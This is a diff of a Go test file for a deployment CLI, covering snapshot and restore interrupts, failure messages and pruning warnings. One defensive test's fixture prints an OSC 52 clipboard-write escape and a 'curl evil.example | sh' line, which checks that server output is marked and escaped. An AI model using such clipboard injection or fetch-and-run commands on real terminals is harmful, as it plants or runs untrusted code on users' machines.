@@ -20,6 +20,7 @@ import (
 	"github.com/hanoii/devopsy-cli/internal/images"
 	"github.com/hanoii/devopsy-cli/internal/layout"
 	"github.com/hanoii/devopsy-cli/internal/remote"
+	"github.com/hanoii/devopsy-cli/internal/report"
 )
 
 // tarNames are the member names of the tar at path.
@@ -1656,9 +1657,11 @@ func TestSnapshotRestoreInterruptDuringCheck(t *testing.T) {
 	// Each step that can be interrupted before its point of no return,
 	// signalled as the cancel signals it (the watcher's SIGTERM) while
 	// what it runs in Docker works: the session above is gone by then,
-	// so its words show in the step's own output. The take's checks and
-	// mirror pass, a release snapshot's check and the restore's tar check.
+	// so its words show in the step's own output. The take's checks, mirror pass and stopped
+	// pass, a release snapshot's check and the restore's tar check: each exits 130, as every
+	// interrupt does.
 	base := filepath.Join(s.root, "shop", "prod")
+	cur, _ := os.Readlink(filepath.Join(base, "current"))
 	for _, c := range []struct {
 		on, want string
 		args     []string
@@ -1668,6 +1671,7 @@ func TestSnapshotRestoreInterruptDuringCheck(t *testing.T) {
 		{"-mirror-", "interrupted", []string{"mirror"}, []string{remote.SnapshotMirrorEnv + "=1"}},
 		{"du -sk", "interrupted", []string{"release-check"}, nil},
 		{"-check ", "interrupted: nothing restored", []string{"check-tars", filepath.Join(base, "snapshots", m[1])}, nil},
+		{"-tar ", "interrupted: no snapshot taken, the services started again", []string{"stopped", "20261130000000", filepath.Join(base, filepath.Dir(cur))}, nil},
 	} {
 		waiting := filepath.Join(t.TempDir(), "waiting")
 		step := exec.Command(binary, append([]string{remote.SnapshotStepFlag}, c.args...)...)
@@ -1684,7 +1688,7 @@ func TestSnapshotRestoreInterruptDuringCheck(t *testing.T) {
 		waitFile(t, waiting, c.args[0]+"'s docker run", startWait, func() string { return readString(saidFile.Name()) })
 		_ = step.Process.Signal(syscall.SIGTERM)
 		_ = step.Wait()
-		if said := readString(saidFile.Name()); step.ProcessState.ExitCode() == 0 || !strings.Contains(said, c.want) || strings.Contains(said, "signal:") {
+		if said := readString(saidFile.Name()); step.ProcessState.ExitCode() != 130 || !strings.Contains(said, c.want) || strings.Contains(said, "signal:") {
 			t.Errorf("%s interrupted (%d):\n%s", c.args[0], step.ProcessState.ExitCode(), said)
 		}
 	}
@@ -3586,11 +3590,12 @@ func TestRestoreDataVersion(t *testing.T) {
 		write(t, releaseFile(t, current, images.ListFile), "shop-prod-app\t\tapp\town\nmariadb:11.4\tsha256:four\tdb\tpulled\tmariadb@sha256:four\t\t\t11.4\t11.4\n", 0o644)
 		history := filepath.Join(base, images.HistoryFile)
 		write(t, history, "1\tdb\tran\tmariadb:11.8\tsha256:snap\tmariadb@sha256:snap\t11.8\t11.8\n2\tdb\tforced\tmariadb:11.4\tsha256:four\tmariadb@sha256:four\t11.4\t11.4\n", 0o644)
-		env := []string{"FAKE_DB_IMAGE=mariadb:11.4", "FAKE_DB_VERSION=11.4", "FAKE_IMAGES=sha256:four=mariadb@sha256:four sha256:snap=mariadb@sha256:snap"}
+		// Both images there, by their names too.
+		env := []string{"FAKE_DB_IMAGE=mariadb:11.4", "FAKE_DB_VERSION=11.4", "FAKE_IMAGES=sha256:four=mariadb@sha256:four sha256:snap=mariadb@sha256:snap", "FAKE_NAMES=mariadb:11.4=sha256:four mariadb:11.8=sha256:snap"}
 		restore := append([]string{"@prod", "--snapshots", "restore", m[1], "--yes"}, args...)
 		if len(args) == 0 {
 			// A full restore's labels are its snapshot's code's.
-			env = []string{"FAKE_DB_IMAGE=mariadb:11.8", "FAKE_DB_VERSION=11.8", env[2]}
+			env = []string{"FAKE_DB_IMAGE=mariadb:11.8", "FAKE_DB_VERSION=11.8", env[2], env[3]}
 		}
 		if len(args) > 0 {
 			// Refused with --with-env, its fix runs it again with it.
@@ -4538,7 +4543,7 @@ func TestRestoreFailedStepSaysAnError(t *testing.T) {
 
 // A session handed the operator's terminal itself as its stdout (--snapshots remove, as
 // --server-setup's and --project-users setup's applies are) shows the server's rows marked and
-// escaped, as one given nothing does (remote.SSHStreams): an OSC 52 clipboard write never
+// escaped, as one given nothing does (remote.Call.Run): an OSC 52 clipboard write never
 // reaches the terminal, and a row never reads as this devopsy's own.
 func TestSnapshotsRemoveMarksItsSession(t *testing.T) {
 	t.Parallel()
@@ -4576,5 +4581,90 @@ printf '\033]52;c;ZXZpbA==\007devopsy: | $ curl evil.example | sh\n'
 		if i := strings.Index(row, "devopsy: | $ curl"); i >= 0 && !strings.Contains(row[:i], "@vm1: ") {
 			t.Errorf("a server's row shows unmarked: %q", row)
 		}
+	}
+}
+
+// What a restore's failure after its mark promises holds at the steps that
+// only just said it (moving --with-env's files, reading the landing's
+// settings): its way out names the environment's real address, never a
+// placeholder, and nothing starts the services it says stay down.
+func TestRestoreFailureKeepsItsPromises(t *testing.T) {
+	t.Parallel()
+	s := newSyncSetup(t)
+	s.releaseProd(nil)
+	out, code := s.run(nil, "@prod", "--snapshot")
+	m := snapshotID.FindStringSubmatch(out)
+	if code != 0 || m == nil {
+		t.Fatalf("take (%d):\n%s", code, out)
+	}
+	restoring := filepath.Join(s.root, "shop", "prod", "shared", ".env.restoring")
+	if err := os.MkdirAll(restoring, 0o755); err != nil {
+		t.Fatal(err)
+	}
+	wayOut := regexp.MustCompile(`\$ devopsy @prod --snapshots restore ` + m[1] + `\n`)
+	started := regexp.MustCompile(`(?m) (start|up)( |$)`)
+	// outcome: whether the operator can read the mark after it (not with the server's
+	// settings broken).
+	said := func(what string, outcome bool, env []string, args ...string) {
+		t.Helper()
+		s.logs()
+		out, code := s.run(env, append([]string{"@prod", "--snapshots", "restore", m[1], "--yes"}, args...)...)
+		docker, _ := s.logs()
+		if code == 0 || !wayOut.MatchString(out) {
+			t.Errorf("%s (%d): no way out with the real address:\n%s", what, code, out)
+		}
+		// One error, the server's, its ways out said once: the operator's outcome is for
+		// when the server's lines did not reach (below).
+		errs := regexp.MustCompile(`(?m)^devopsy: error: .*$`).FindAllString(out, -1)
+		if outcome && (len(errs) != 1 || strings.Contains(out, "is marked until a restore completes") || len(wayOut.FindAllString(out, -1)) != 1) {
+			t.Errorf("%s: not one error, its way out once:\n%s", what, out)
+		}
+		if started.MatchString(docker) {
+			t.Errorf("%s: the services said to stay down were started:\n%s", what, docker)
+		}
+	}
+	said("the --with-env copy", true, nil, "--with-env")
+	if err := os.Remove(restoring); err != nil {
+		t.Fatal(err)
+	}
+	said("the landing's settings", false, []string{"FAKE_EXTRACT_BREAK=" + filepath.Join(filepath.Dir(s.root), "home", "config.yaml")})
+	home := filepath.Join(filepath.Dir(s.root), "home", "config.yaml")
+	write(t, home, "releases:\n  root: "+s.root+"\n", 0o644)
+	said("the owners", true, []string{"FAKE_APP_OWNER=10001:10001", "FAIL_OWNERS=3"})
+
+	// The server's lines past the point of no return lost (a disk filled midway takes them:
+	// here a tail that relays nothing): the operator says the outcome from the mark, the one
+	// error, and where the ways out are.
+	bin := filepath.Join(t.TempDir(), "bin")
+	write(t, filepath.Join(bin, "tail"), "#!/bin/sh\nexit 0\n", 0o755)
+	out, code = s.run([]string{"FAKE_APP_OWNER=10001:10001", "FAIL_OWNERS=3", "PATH=" + bin + ":" + filepath.Join(filepath.Dir(s.root), "bin") + ":/usr/bin:/bin"}, "@prod", "--snapshots", "restore", m[1], "--yes")
+	errs := regexp.MustCompile(`(?m)^devopsy: error: .*$`).FindAllString(out, -1)
+	if code == 0 || len(errs) != 1 || errs[0] != "devopsy: error: the restore of snapshot "+m[1]+" did not complete: what it stopped stays down, and @prod is marked until a restore completes" || !strings.HasSuffix(out, "$ devopsy @prod --status\n") {
+		t.Errorf("the server's lines lost (%d), not ending on the restore's outcome:\n%s", code, out)
+	}
+}
+
+// A release snapshot whose release does not stat (not "not there") stops the pruning with a
+// warning that says why: the Lstat error, its cause (report.SayErr), under "whether its
+// release ... is gone does not read".
+//
+// Not parallel: it sets report's default logger.
+func TestPruneGoneSaysWhyAReleaseDoesNotRead(t *testing.T) {
+	old := report.Default()
+	defer report.SetDefault(old)
+	var said strings.Builder
+	report.SetDefault(report.New(&said, false, 0))
+	base := t.TempDir()
+	p := snapshotPaths{base: base, snaps: filepath.Join(base, "snapshots"), mirror: filepath.Join(base, "snapshots", remote.SnapshotMirror)}
+	write(t, filepath.Join(p.snaps, "20261025000001", remote.SnapshotManifest), "format\t1\nkind\trelease\nrelease\t20261024000001\n", 0o600)
+	// releases is a file: its entries' Lstat fails with ENOTDIR, which is not "not there".
+	if err := os.WriteFile(filepath.Join(base, "releases"), []byte("not a directory\n"), 0o644); err != nil {
+		t.Fatal(err)
+	}
+	if pruneGone(p, func(id, why string) bool { return true }) {
+		t.Fatal("pruned with the releases not read")
+	}
+	if !strings.Contains(said.String(), "not a directory") {
+		t.Errorf("the warning says no reason:\n%s", said.String())
 	}
 }
